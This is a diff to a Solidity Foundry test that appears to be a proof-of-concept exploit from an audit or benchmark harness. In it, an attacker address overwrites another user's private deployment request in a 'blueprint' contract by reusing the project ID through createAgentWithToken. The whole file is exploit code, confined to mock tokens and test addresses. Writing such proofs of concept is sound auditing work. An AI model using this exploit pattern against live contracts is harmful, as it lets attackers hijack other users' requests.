@@ -1,35 +1,72 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
-import "../MockERC721.sol";
+import "../MockERC20.sol";
 
 contract Exploit_205_L04_r1 is ExhibitHarness {
+    address internal constant ATTACKER = address(0xBEEF);
+    address internal constant PRIVATE_WORKER = address(0x1111);
+    bytes32 internal constant P = bytes32(uint256(0x1234));
+    string internal constant PROPOSAL = "proposal";
+    string internal constant URL1 = "https://a";
+    string internal constant URL2 = "https://b";
+
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_specific_timing", 1);
 
-        address attacker = address(0xBEEF);
-        _attacker(attacker);
+        _victim(ATTACKER);
+        _attacker(ATTACKER);
         _protocol(address(blueprint));
+        _measureToken(address(mockToken));
 
-        MockERC721 nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
-        nft.mint(attacker, 1);
-        nft.mint(attacker, 2);
+        _setupPayment();
+        _fundAttacker();
 
-        bytes32 pid = keccak256("duplicate-nft-project");
-        string memory proposal = "base64Proposal";
-        string memory url1 = "https://example.com/1";
-        string memory url2 = "https://example.com/2";
+        vm.prank(ATTACKER);
+        bytes32 req1 = blueprint.createProjectIDAndPrivateDeploymentRequest(
+            P, PROPOSAL, PRIVATE_WORKER, URL1
+        );
 
-        vm.startPrank(attacker);
-        bytes32 req1 = blueprint.createAgentWithNFT(pid, proposal, address(0), url1, 1);
-        bytes32 req2 = blueprint.createAgentWithNFT(pid, proposal, address(0), url2, 2);
-        vm.stopPrank();
+        bool ok = _attemptPublic();
+        assertTrue(ok, "second request should succeed and overwrite private request");
 
-        // If the overwrite bug exists, both calls succeed and collide on the same request ID.
-        assertEq(req1, req2, "requests should collide");
-        assertEq(uint256(blueprint.nftTokenIdMap(1)), 2, "token 1 should be marked used");
-        assertEq(uint256(blueprint.nftTokenIdMap(2)), 2, "token 2 should be marked used");
+        (uint8 status, address worker) = _getStatus(req1);
+        assertEq(status, 1, "private request not overwritten to Issued");
+        assertEq(worker, address(0), "private worker still assigned");
+    }
+
+    function _setupPayment() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+    }
+
+    function _fundAttacker() private {
+        mockToken.mint(ATTACKER, 1000e18);
+        vm.prank(ATTACKER);
+        mockToken.approve(address(blueprint), type(uint256).max);
+    }
+
+    function _attemptPublic() private returns (bool success) {
+        vm.prank(ATTACKER);
+        (success, ) = address(blueprint).call(
+            abi.encodeWithSignature(
+                "createAgentWithToken(bytes32,string,address,string,address)",
+                P,
+                PROPOSAL,
+                address(0),
+                URL2,
+                address(mockToken)
+            )
+        );
+    }
+
+    function _getStatus(bytes32 req) private view returns (uint8 status, address worker) {
+        (bool ok, bytes memory data) = address(blueprint).staticcall(
+            abi.encodeWithSignature("requestDeploymentStatus(bytes32)", req)
+        );
+        require(ok, "status call failed");
+        (status, worker) = abi.decode(data, (uint8, address));
     }
 }
